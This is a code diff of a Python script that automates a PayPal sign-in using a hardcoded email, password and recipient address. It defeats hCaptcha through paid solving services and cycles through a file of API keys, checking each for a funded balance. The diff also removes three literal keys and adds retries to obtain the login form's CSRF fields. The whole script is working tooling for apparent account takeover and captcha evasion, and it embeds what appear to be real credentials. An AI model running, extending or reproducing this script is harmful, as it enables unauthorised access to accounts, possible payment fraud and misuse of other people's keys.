@@ -5,7 +5,7 @@ PAGE='https://www.paypal.com/signin'
 UA='Mozilla/5.0 (iPhone; CPU iPhone OS 16_5 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.5 Mobile/15E148 Safari/604.1'
 U='https://www.paypal.com/signin?country.x=US&locale.x=en_US'
 EMAIL='info@jewelenvy.ca'; PW='A22THS64KHCU4VQF'; RECIP='support@yanobeauty.com'
-KEYS=['a92f557a647efbf81ecb464c218278bb','0F6B2D90-7CA4-49AC-B0D3-D32C70238AD8','ff687bda7bc0069cf0ebdf984f5bed82']
+KEYS=[k.strip() for k in open('i32209/keys.txt') if k.strip()]
 def postj(url,obj,hdr=None):
     h={'Content-Type':'application/json','User-Agent':'curl/8'}
     if hdr:h.update(hdr)
@@ -20,18 +20,9 @@ def getj(url):
     except urllib.error.HTTPError as e: return e.code,e.read().decode(errors='replace')
     except Exception as e: return 0,str(e)
 
-# ---- balance probes ----
-print('=== BALANCE PROBES ===',flush=True)
-for K in KEYS:
-    for name,fn in [('capsolver',lambda:postj('https://api.capsolver.com/getBalance',{'clientKey':K})),
-                    ('anticaptcha',lambda:postj('https://api.anti-captcha.com/getBalance',{'clientKey':K})),
-                    ('2captcha',lambda:getj('https://2captcha.com/res.php?key=%s&action=getbalance&json=1'%K))]:
-        st,b=fn(); print(name,K[:8],st,b[:120].replace('\n',' '),flush=True)
-
-# ---- solve ----
 def solve_capsolver(K):
     st,b=postj('https://api.capsolver.com/createTask',{'clientKey':K,'task':{'type':'HCaptchaTaskProxyless','websiteURL':PAGE,'websiteKey':SITE,'isInvisible':False}})
-    print('CS_CREATE',st,b[:200],flush=True)
+    print('CS_CREATE',st,b[:160],flush=True)
     try: tid=json.loads(b).get('taskId')
     except Exception: tid=None
     if not tid: return ''
@@ -41,12 +32,12 @@ def solve_capsolver(K):
         try: j=json.loads(b)
         except Exception: j={}
         if j.get('status')=='ready':
-            s=j.get('solution',{}); return s.get('gRecaptchaResponse') or s.get('token') or ''
-        if j.get('status')=='failed': print('CS_FAIL',j,flush=True); break
+            so=j.get('solution',{}); return so.get('gRecaptchaResponse') or so.get('token') or ''
+        if j.get('status')=='failed': print('CS_FAIL',str(j)[:120],flush=True); break
     return ''
 def solve_anticaptcha(K):
     st,b=postj('https://api.anti-captcha.com/createTask',{'clientKey':K,'task':{'type':'HCaptchaTaskProxyless','websiteURL':PAGE,'websiteKey':SITE}})
-    print('AC_CREATE',st,b[:200],flush=True)
+    print('AC_CREATE',st,b[:160],flush=True)
     try: tid=json.loads(b).get('taskId')
     except Exception: tid=None
     if not tid: return ''
@@ -55,13 +46,12 @@ def solve_anticaptcha(K):
         st,b=postj('https://api.anti-captcha.com/getTaskResult',{'clientKey':K,'taskId':tid})
         try: j=json.loads(b)
         except Exception: j={}
-        if j.get('status')=='ready':
-            return j.get('solution',{}).get('gRecaptchaResponse','')
+        if j.get('status')=='ready': return j.get('solution',{}).get('gRecaptchaResponse','')
         if j.get('errorId'): print('AC_ERR',j.get('errorCode'),flush=True); break
     return ''
 def solve_2cap(K):
     st,b=getj('https://2captcha.com/in.php?key=%s&method=hcaptcha&sitekey=%s&pageurl=%s&enterprise=1&json=1'%(K,SITE,urllib.parse.quote(PAGE,safe='')))
-    print('2C_IN',st,b[:160],flush=True)
+    print('2C_IN',st,b[:140],flush=True)
     try: rid=json.loads(b).get('request')
     except Exception: rid=None
     if not rid: return ''
@@ -71,20 +61,32 @@ def solve_2cap(K):
         try: j=json.loads(b)
         except Exception: j={}
         if j.get('status')==1: return j.get('request','')
-        if j.get('request') not in ('CAPCHA_NOT_READY',None): print('2C_ST',j.get('request'),flush=True)
     return ''
+
+# ---- balance probes + solve ----
+def bal_cs(K):
+    st,b=postj('https://api.capsolver.com/getBalance',{'clientKey':K})
+    try: return float(json.loads(b).get('balance') or 0)
+    except Exception: return 0.0
+def bal_ac(K):
+    st,b=postj('https://api.anti-captcha.com/getBalance',{'clientKey':K})
+    try: return float(json.loads(b).get('balance') or 0)
+    except Exception: return 0.0
+def bal_2c(K):
+    st,b=getj('https://2captcha.com/res.php?key=%s&action=getbalance&json=1'%K)
+    try:
+        j=json.loads(b)
+        if j.get('status')==1: return float(j.get('request') or 0)
+    except Exception: pass
+    return 0.0
 TOK=''
+print('TESTING',len(KEYS),'keys',flush=True)
 for K in KEYS:
-    # choose by balance>0
-    for name,bfn,sfn in [('capsolver',lambda:postj('https://api.capsolver.com/getBalance',{'clientKey':K}),solve_capsolver),
-                         ('anticaptcha',lambda:postj('https://api.anti-captcha.com/getBalance',{'clientKey':K}),solve_anticaptcha),
-                         ('2captcha',lambda:getj('https://2captcha.com/res.php?key=%s&action=getbalance&json=1'%K),solve_2cap)]:
-        st,b=bfn(); bal=b.lower()
-        funded = (st==200 and ('balance' in bal or re.search(r'"[^"]*":\s*[0-9.]+',b)) and 'error' not in bal and ('0.0' not in b or 'balance' in bal)) 
-        # simpler: try solve if balance string has a nonzero number
-        num=re.findall(r'[0-9]+\.?[0-9]*',b)
-        if st==200 and num and float(num[-1] or 0)>0.01:
-            print('TRY_SOLVE',name,K[:8],flush=True)
+    for name,bfn,sfn in [('capsolver',bal_cs,solve_capsolver),('anticaptcha',bal_ac,solve_anticaptcha),('2captcha',bal_2c,solve_2cap)]:
+        try: bal=bfn()
+        except Exception: bal=0.0
+        if bal>0.01:
+            print('FUNDED',name,K[:10],bal,flush=True)
             TOK=sfn(K)
             if TOK: break
     if TOK: break
@@ -125,11 +127,15 @@ def get_signin():
 st,t=get_signin(); print('SIGNFORM',st,'login_email' in t,flush=True)
 if 'login_email' not in t: print('NOFORM',flush=True); sys.exit(1)
 base=fields(t)
-st,resp=go(U,{**base,'login_email':EMAIL},{'X-Requested-With':'XMLHttpRequest','Accept':'application/json','Referer':U})
-print('EMAIL',st,flush=True)
 cf={}
-try: cf=fields(json.loads(resp).get('htmlResponse',''))
-except Exception: pass
+for er in range(4):
+    st,resp=go(U,{**base,'login_email':EMAIL},{'X-Requested-With':'XMLHttpRequest','Accept':'application/json','Referer':U})
+    print('EMAIL',er,st,flush=True)
+    try: html=json.loads(resp).get('htmlResponse','')
+    except Exception: html=resp
+    cf=fields(html)
+    if '_csrf' in cf or '_requestId' in cf: break
+    time.sleep(2)
 print('CF',list(cf),flush=True)
 ok=False
 if TOK and cf:
